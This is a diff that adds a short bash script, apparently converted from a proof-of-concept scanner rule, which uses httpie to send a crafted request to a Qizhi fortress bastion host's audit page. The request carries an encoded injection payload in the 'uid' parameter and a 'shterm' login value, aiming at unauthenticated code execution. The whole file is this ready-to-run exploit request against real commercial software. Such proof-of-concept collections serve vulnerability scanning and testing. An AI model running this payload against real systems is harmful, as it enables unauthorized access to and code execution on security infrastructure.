@@ -1,0 +1,6 @@
+#!/bin/bash
+# Converted from pocs\qizhi-fortressaircraft-unauthorized.yml
+
+
+echo "Using ./bin/httpie.exe to run rule r0..."
+./bin/httpie.exe GET "$1/audit/gui_detail_view.php?token=1&id=%5C&uid=%2Cchr(97))%20or%201:%20print%20chr(121)%2bchr(101)%2bchr(115)%0d%0a%23&login=shterm"
